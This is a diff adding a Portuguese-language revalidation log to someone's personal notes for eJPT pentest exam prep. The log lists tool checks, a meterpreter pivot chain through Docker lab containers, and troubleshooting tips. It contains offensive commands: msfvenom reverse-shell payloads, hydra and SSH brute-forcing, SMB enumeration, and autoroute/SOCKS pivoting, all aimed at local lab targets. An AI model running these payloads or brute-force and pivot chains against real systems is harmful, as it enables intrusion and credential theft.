@@ -847,5 +847,72 @@ Tudo abaixo rodou nesta máquina hoje. Nada aqui é `--version` puro.
 Gastei 3 tentativas de `smbclient-impacket` com a sintaxe errada antes de ler o `--help` do wrapper.
 Regra: wrapper novo → `--help` primeiro, 5 segundos, em vez de adivinhar sintaxe herdada do Samba.
 
+---
+
+# REVALIDAÇÃO 25/DEZ — 19:55 a 20:00 (véspera; voucher comprado amanhã)
+
+Execução real nesta máquina, agora. Lab subiu do zero com `bash lab_up.sh` (sem root, sem download);
+o lab de pivô subiu com `bash pivot_up.sh` e foi **revalidado ponta a ponta** (§ abaixo).
+
+| Ferramenta | Versão | Teste de hoje (comando → saída) | Veredito |
+|---|---|---|---|
+| nmap | 7.993 | `-Pn -sT -p 21,22,80,139,445,2121,2222,3000,8080 127.0.0.1` → 2121 ccproxy-ftp, 2222 EtherNetIP-1, 3000 ppp, 8080 http-proxy OPEN; `-p139,445 --script smb-os-discovery,smb-vuln-ms17-010,smb-enum-shares 172.28.77.11` → Samba 4.19.9, shares publico/financeiro/rh/IPC$, **sem linha VULNERABLE** | ✅ |
+| msfconsole | 6.4.126-dev | `search` dos módulos do exame: ms17_010_eternalblue, ms17_010_psexec, smb_doublepulsar_rce, vsftpd_234_backdoor, scanner/ftp/anonymous, scanner/ftp/ftp_login, scanner/ssh/ssh_login — todos presentes | ✅ |
+| msfvenom | 6.4.126-dev | `linux/x64/shell_reverse_tcp` → elf 194 B; `linux/x64/meterpreter/reverse_tcp` → elf 250 B | ✅ |
+| hydra | 9.8dev | FTP 2121 → `msfadmin:msfadmin` em 1 s; http-post-form no DVWA → "achou" `admin:senha123` (**falso positivo**, senha real é `password`) ; SSH → `Compiled without LIBSSH` | ✅ FTP/HTTP · ❌ SSH/RDP |
+| gobuster | 3.8.2 | `dir -u localhost:8080 -w wordlists/common.txt` → .gitignore, .htaccess, config, docs, external, index.php, phpinfo.php, robots.txt, server-status | ✅ |
+| sqlmap | 1.8.12#pip | `-u localhost:3000/rest/products/search?q=apple --batch` → "all tested parameters do not appear to be injectable" (app corrigido; 31× HTTP 500) | ✅ executa e conclui |
+| netcat | OpenBSD 1.226 | listener `nc -lvnp 4449` recebeu `PROVA_NC_25DEZ` da conexão local | ✅ (sem `-e`) |
+| john | 1.9.0-jumbo | hash md5crypt de "password" → crackeado com pass-10k (11.11 g/s); `--show` → 1 cracked | ✅ |
+| searchsploit | ~/bin/searchsploit | `eternalblue` → windows/remote/42031.py, 42315.py, windows_x86-64/remote/42030.py | ✅ |
+| smbclient-impacket | impacket 0.13.1 | `-no-pass guest@172.28.77.11` → `shares` (publico/financeiro/rh/IPC$) + `use publico` → `ls` → leia-me.txt (29 B) | ✅ |
+| smbclient (Samba 4.19.5) | ~/bin/smbclient | `-L //172.28.77.11 -N` e `-m NT1` → `NT_STATUS_CONNECTION_DISCONNECTED` / `invalid value 'SMB1'` (SMB1 morto no Samba 4.19 — usar impacket) | ✅ só SMB2/3 |
+| ssh_brute.py | venv pentest (paramiko 5.1.0) | `-t 127.0.0.1 -p 2222 -l msfadmin -w msfadmin` → `[+] SUCESSO: msfadmin:msfadmin` em 0,1 s | ✅ |
+| help offline | ajuda.py | `python3 ajuda.py 445` → responde as linhas do SMB/MS17-010 | ✅ |
+
+## Pivô — cadeia revalidada hoje (autoroute + socks_proxy, prova no log do alvo)
+
+```
+# foothold meterpreter (aqui: docker exec no DVWA, que é o host de borda 172.20.0.4)
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=172.20.0.1 LPORT=4445 -f elf -o ~/m.elf
+docker cp ~/m.elf libertus-dvwa:/tmp/m; docker exec libertus-dvwa chmod +x /tmp/m
+# rc do msf: multi/handler → exploit -j | post/multi/manage/autoroute (SESSION 1, 172.20.0.0/16)
+#            → auxiliary/server/socks_proxy (SRVPORT 1080, VERSION 5) → run -j
+proxychains4 -q curl -si http://172.20.0.3:8081/
+  -> HTTP/1.1 200 OK | X-Powered-By: PHP/8.3.35
+docker logs pivot-internal
+  -> [Sat Dec 26 00:59:09 2026] 172.20.0.4:36368 [200]: GET /     <-- origem = host de borda
+```
+`route print` depois do autoroute: `172.20.0.0/255.255.0.0 -> Session 1` e `172.30.0.0/255.255.255.0 -> Session 1`.
+Prova de pivô é o **IP de origem no log do alvo** (172.20.0.4), não "o comando rodou".
+
+## Duas armadilhas novas medidas hoje
+
+1. **`--wordlist=~/...` não expande o tilde** — bash só expande `~` no início da palavra. O john
+   responde `fopen: ~/LIBERTUS/ejpt/wordlists/pass-10k.txt: No such file or directory`.
+   Usar caminho absoluto (`/home/libertus/...`) ou `--wordlist="$HOME/..."`.
+2. **hydra http-post-form continua mentindo** no DVWA: com `-p senha123` ele diz "valid password
+   found" (a senha real é `password`) — o CSRF token da página faz o hydra confundir. Confirmar
+   com `curl -i` antes de acreditar.
+
+## Lab — 20:00
+
+| Alvo | Estado |
+|---|---|
+| DVWA :8080 | ✅ 302 → login (admin:password) |
+| Juice Shop :3000 | ✅ 200 |
+| SSH :2222 | ✅ ABERTO (msfadmin:msfadmin — ssh_brute 0,1 s) |
+| FTP :2121 | ✅ ABERTO (msfadmin:msfadmin — hydra 1 s) |
+| SMB1 172.28.77.11 | ✅ UP — publico/financeiro/rh/IPC$ (impacket) |
+| SMB2 172.28.77.12 | ✅ UP |
+| SMB relayable 172.28.77.50 | ✅ running |
+| Pivot | ✅ subiu, validado, e **derrubado** (`pivot_up.sh down`) para não ocupar porta |
+
+## Disco
+
+`df -h /` às 19:55 → 583 MB livres (100%); às 20:00, depois do lab de pivô subir e descer → **4,0 GB
+livres (96%)**. Não sei explicar a liberação (não rodei prune nenhum) — registro para não inventar
+causa. Segue o alerta: não instalar/puxar imagem antes do exame sem checar `df -h /`.
+
 
 
